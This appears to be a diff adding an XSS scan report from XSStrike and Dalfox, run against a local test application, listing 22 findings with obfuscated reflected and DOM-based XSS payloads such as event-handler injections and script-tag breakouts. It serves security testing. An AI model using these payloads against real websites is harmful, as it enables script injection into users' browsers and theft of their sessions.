@@ -1,0 +1,200 @@
+XSS
+============================================================
+
+: http://127.0.0.1:9090/
+: 2026-04-13 22:27:20
+: test
+
+:
+  XSStrike: 15 
+  Dalfox: 7 
+  : 22 
+
+:
+  High: 6 
+  Medium: 1 
+  Unknown: 15 
+
+:
+------------------------------------------------------------
+
+ #1
+  : XSStrike
+  URL: http://127.0.0.1:9090/xss/reflect/onmouseover_unquoted
+  : in
+  Payload: ><d3v%09ONpOintereNTeR%09=%09confirm()>v3dm0s
+  : N/A
+  : N/A
+
+ #2
+  : XSStrike
+  URL: http://127.0.0.1:9090/xss/reflect/js3_notags
+  : in
+  Payload: <a%0aOnPOiNTEREnTeR%0a=%0aa=prompt,a()%0dx>v3dm0s
+  : N/A
+  : N/A
+
+ #3
+  : XSStrike
+  URL: http://127.0.0.1:9090/xss/reflect/doubq1
+  : in
+  Payload: <DeTaiLS%09oNpoiNTeReNter+=+[8].find(confirm)>
+  : N/A
+  : N/A
+
+ #4
+  : XSStrike
+  URL: http://127.0.0.1:9090/xss/reflect/basic_in_tag
+  : in
+  Payload: <D3V%0aOnMoUseOvER+=+confirm()>v3dm0s
+  : N/A
+  : N/A
+
+ #5
+  : XSStrike
+  URL: http://127.0.0.1:9090/xss/reflect/js6_sq
+  : in
+  Payload: <DETAiLs%0dOnpoInTeReNTEr%09=%09a=prompt,a()>
+  : N/A
+  : N/A
+
+ #6
+  : XSStrike
+  URL: http://127.0.0.1:9090/xss/reflect/js4_dq
+  : in
+  Payload: <a/+/OnmoUSEOVer%0a=%0a[8].find(confirm)>v3dm0s
+  : N/A
+  : N/A
+
+ #7
+  : XSStrike
+  URL: http://127.0.0.1:9090/xss/reflect/oneclick1
+  : in
+  Payload: \"%0daUtoFoCuS%0dOnfOcus=confirm()%0d\"
+  : N/A
+  : N/A
+
+ #8
+  : XSStrike
+  URL: http://127.0.0.1:9090/xss/reflect/full1
+  : in
+  Payload: <DetaILs%0dONtoGgLE%0a=%0aconfirm()%0dx//
+  : N/A
+  : N/A
+
+ #9
+  : XSStrike
+  URL: http://127.0.0.1:9090/xss/reflect/textarea1
+  : in
+  Payload: <d3v%0aONMOUSeoVEr%09=%09[8].find(confirm)%0dx>v3dm0s
+  : N/A
+  : N/A
+
+ #10
+  : XSStrike
+  URL: http://127.0.0.1:9090/xss/reflect/js3
+  : in
+  Payload: <A/+/oNmOuSeovER%0d=%0d[8].find(confirm)%0dx>v3dm0s
+  : N/A
+  : N/A
+
+ #11
+  : XSStrike
+  URL: http://127.0.0.1:9090/xss/reflect/js_script_close
+  : in
+  Payload: <HTmL/+/OnmOUSeoveR+=+(prompt)``>
+  : N/A
+  : N/A
+
+ #12
+  : XSStrike
+  URL: http://127.0.0.1:9090/xss/reflect/enc2
+  : in
+  Payload: \";confirm()//
+  : N/A
+  : N/A
+
+ #13
+  : XSStrike
+  URL: http://127.0.0.1:9090/xss/reflect/onmouseover
+  : in
+  Payload: "><deTaILS%0doNtoggLe%09=%09[8].find(confirm)%0dx>
+  : N/A
+  : N/A
+
+ #14
+  : XSStrike
+  URL: http://127.0.0.1:9090/xss/reflect/textarea2
+  : in
+  Payload: <d3v/+/oNPoINterenteR%0a=%0aa=prompt,a()%0dx>v3dm0s
+  : N/A
+  : N/A
+
+ #15
+  : XSStrike
+  URL: http://127.0.0.1:9090/xss/reflect/rs1
+  : in
+  Payload: <dETAiLs/+/onTOgGlE+=+confirm()//
+  : N/A
+  : N/A
+
+ #16
+  : Dalfox
+  URL: http://127.0.0.1:9090/xss/dom/domwrite?in=%3Balert%281%29%3B
+  : 
+  Payload: 
+  : High
+  : V
+
+ #17
+  : Dalfox
+  URL: http://127.0.0.1:9090/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E
+  : 
+  Payload: 
+  : High
+  : V
+
+ #18
+  : Dalfox
+  URL: http://127.0.0.1:9090/xss/reflect/onmouseover?in=changeme4%27%22%3E%3Csvg%2Fonload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+  : in
+  Payload: '"><svg/onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+  : Medium
+  : R
+  : 7 line:  put value="changeme4'"><svg/onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f"...
+
+ #19
+  : Dalfox
+  URL: http://127.0.0.1:9090/xss/reflect/onmouseover?in=changeme4%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+  : in
+  Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+  : High
+  : V
+  : 7 line:  put value="changeme4'"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#...
+
+ #20
+  : Dalfox
+  URL: http://127.0.0.1:9090/xss/reflect/onmouseover_div_unquoted?in=changeme6%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+  : in
+  Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+  : High
+  : V
+
+ #21
+  : Dalfox
+  URL: http://127.0.0.1:9090/xss/reflect/full1?in=change_me%3C%2FScriPt%3E%3CsCripT+id%3Ddalfox%3Ealert%281%29%3C%2FsCriPt%3E
+  : in
+  Payload: </ScriPt><sCripT id=dalfox>alert(1)</sCriPt>
+  : High
+  : V
+  : 6 line:  &quot; is: change_me</ScriPt><sCripT id=dalfox>alert(1)</sCriPt>...
+
+ #22
+  : Dalfox
+  URL: http://127.0.0.1:9090/xss/reflect/basic?in=2change%3C%2FScriPt%3E%3CsCripT+id%3Ddalfox%3Ealert%281%29%3C%2FsCriPt%3E
+  : in
+  Payload: </ScriPt><sCripT id=dalfox>alert(1)</sCriPt>
+  : High
+  : V
+  : 1 line:  2change</ScriPt><sCripT id=dalfox>alert(1)</sCriPt>...
+
